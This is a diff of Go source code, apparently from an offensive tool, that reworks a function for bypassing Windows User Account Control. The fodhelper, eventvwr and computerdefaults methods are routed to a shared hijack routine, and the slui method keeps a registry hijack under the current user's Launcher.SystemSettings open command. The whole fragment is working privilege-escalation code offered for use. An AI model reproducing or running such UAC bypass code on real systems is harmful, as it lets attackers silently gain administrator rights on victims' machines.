@@ -120,17 +120,20 @@ func elevate(cmd string) (string, error) {
 }
 
 func tryUACBypass(method, cmd string) error {
-	// Use reg.exe for registry hijack (common UAC bypass)
+	// The registry-backed methods share the uac_bypass registry (build-range
+	// checks + state-restoring hijack) so the standalone fodhelper/eventvwr/
+	// computerdefaults tasks behave exactly like uac_bypass.
+	switch method {
+	case "fodhelper", "eventvwr", "computerdefaults":
+		_, err := uacBypass(method, cmd)
+		return err
+	}
+	// slui keeps its own Launcher.SystemSettings path: it is launched with the
+	// "runas" verb rather than as an auto-elevated trigger.
 	var regPath string
 	switch method {
-	case "fodhelper":
-		regPath = `HKCU\Software\Classes\ms-settings\Shell\Open\command`
 	case "slui":
 		regPath = `HKCU\Software\Classes\Launcher.SystemSettings\Shell\Open\command`
-	case "eventvwr":
-		regPath = `HKCU\Software\Classes\mscfile\Shell\Open\command`
-	case "computerdefaults":
-		regPath = `HKCU\Software\Classes\ms-settings\Shell\Open\command`
 	default:
 		return fmt.Errorf("unknown method")
 	}
